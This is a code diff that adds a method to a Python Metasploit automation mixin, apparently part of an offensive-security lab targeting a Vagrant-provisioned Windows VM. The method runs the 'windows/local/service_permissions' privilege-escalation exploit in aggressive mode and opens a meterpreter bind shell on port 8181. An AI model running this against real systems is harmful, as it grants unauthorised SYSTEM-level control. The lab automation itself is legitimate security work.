@@ -120,6 +120,20 @@ class MsfModuleMixin:
 
         return self.get_session_id(result, rhost)
 
+    def privesc_service_permissions(self, rhost: str, session_id: Any) -> str | None:
+        # Local privesc against a weakly-permissioned LocalSystem service (provisioned
+        # by vagrant/target/windows-up-down-script/up-weaksvc.ps1). AGGRESSIVE tries
+        # every vulnerable service. Payload/arch may need tuning on the VM.
+        result = self.run_module(
+                        module_type = 'exploit',
+                        module_name = 'windows/local/service_permissions',
+                        module_params = {'SESSION': session_id, 'AGGRESSIVE': True},
+                        payload_name = 'windows/meterpreter/bind_tcp',
+                        payload_params = {'RHOST': rhost, 'LPORT': 8181},
+                )
+
+        return self.get_session_id(result, rhost)
+
     def post_shell_to_meterpreter(self, session_id: Any) -> str | None:
         self.run_module(
                         module_type = 'post',
